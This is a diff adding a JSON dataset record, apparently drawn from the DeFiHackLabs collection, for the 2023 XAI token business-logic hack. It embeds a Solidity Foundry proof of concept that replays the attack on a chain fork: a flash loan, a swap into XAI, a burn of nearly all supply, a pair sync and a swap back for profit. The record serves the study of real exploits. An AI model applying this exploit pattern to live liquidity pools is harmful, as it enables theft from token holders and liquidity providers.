@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20231115_xai",
+  "slug": "xai_businesslogicfl",
+  "vuln_type": "Business Logic Flaw",
+  "protocol_name": "XAI",
+  "attack_date": "2023-11-15",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "XAI - Business Logic Flaw - Lost: Unclear - Lost: Unclear",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"./../basetest.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : Unclear\n// Attacker : https://bscscan.com/address/0xea75aec151f968b8de3789ca201a2a3a7faeefba\n// Attack Contract : https://bscscan.com/address/0x7b11ae85f73b7ee6aa84cc91430581bd952d9ffa\n// Vulnerable Contract : https://bscscan.com/address/0x570ce7b89c67200721406525e1848bca6ff5a6f3\n// Attack Tx : https://app.blocksec.com/explorer/tx/bsc/0x2b251e456c434992b9ac7ec56dc166550c4cd7db3adefbf7eb3ab91cef55f9bf\n\n// @Info\n// Vulnerable Contract Code : https://bscscan.com/address/0x570ce7b89c67200721406525e1848bca6ff5a6f3#code#L646\n\n// @Analysis\n// Post-mortem :\n// Twitter Guy : https://x.com/MetaSec_xyz/status/1724683082064855455\n// Hacking God :\n\ninterface IXAI is IERC20 {\n    function burn(\n        uint256 amount\n    ) external;\n}\n\ncontract XAIExploit is BaseTestWithBalanceLog {\n    IERC20 private constant WBNB = IERC20(0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c);\n    IXAI private constant XAI = IXAI(0x570Ce7b89c67200721406525e1848bca6fF5A6F3);\n    DVM private constant DPPOracle = DVM(0xFeAFe253802b77456B4627F8c2306a9CeBb5d681);\n    Uni_Router_V2 private constant PancakeRouter = Uni_Router_V2(0x10ED43C718714eb63d5aA57B78B54704E256024E);\n    Uni_Pair_V2 private constant XAI_WBNB = Uni_Pair_V2(0xe633c651e6B3F744e7DeD314CDb243cf606A5F5B);\n\n    uint256 blocknumToForkFrom = 33_503_556;\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", blocknumToForkFrom);\n        vm.label(address(WBNB), \"WBNB\");\n        vm.label(address(XAI), \"XAI\");\n        vm.label(address(DPPOracle), \"DPPOracle\");\n        vm.label(address(PancakeRouter), \"PancakeRouter\");\n        vm.label(address(XAI_WBNB), \"XAI_WBNB\");\n    }\n\n    function testExploit() public {\n        emit log_named_decimal_uint(\n            \"Exploiter WBNB balance before attack\", WBNB.balanceOf(address(this)), WBNB.decimals()\n        );\n\n        XAI.approve(address(PancakeRouter), type(uint256).max);\n        DPPOracle.flashLoan(WBNB.balanceOf(address(DPPOracle)), 0, address(this), bytes(\"_\"));\n\n        emit log_named_decimal_uint(\n            \"Exploiter WBNB balance after attack\", WBNB.balanceOf(address(this)), WBNB.decimals()\n        );\n    }\n\n    function DPPFlashLoanCall(address sender, uint256 baseAmount, uint256 quoteAmount, bytes calldata data) external {\n        WBNB.approve(address(PancakeRouter), type(uint256).max);\n        WBNBToXAI();\n        uint256 burnAmount = XAI.totalSupply() - 4596;\n        XAI.burn(burnAmount);\n        XAI_WBNB.sync();\n        XAIToWBNB();\n        WBNB.transfer(address(DPPOracle), baseAmount);\n    }\n\n    function WBNBToXAI() private {\n        address[] memory path = new address[](2);\n        path[0] = address(WBNB);\n        path[1] = address(XAI);\n        PancakeRouter.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            WBNB.balanceOf(address(this)), 0, path, address(this), block.timestamp + 1000\n        );\n    }\n\n    function XAIToWBNB() private {\n        address[] memory path = new address[](2);\n        path[0] = address(XAI);\n        path[1] = address(WBNB);\n        PancakeRouter.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            XAI.balanceOf(address(this)), 0, path, address(this), block.timestamp + 1000\n        );\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2023-11/XAI_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "Unclear"
+  }
+}
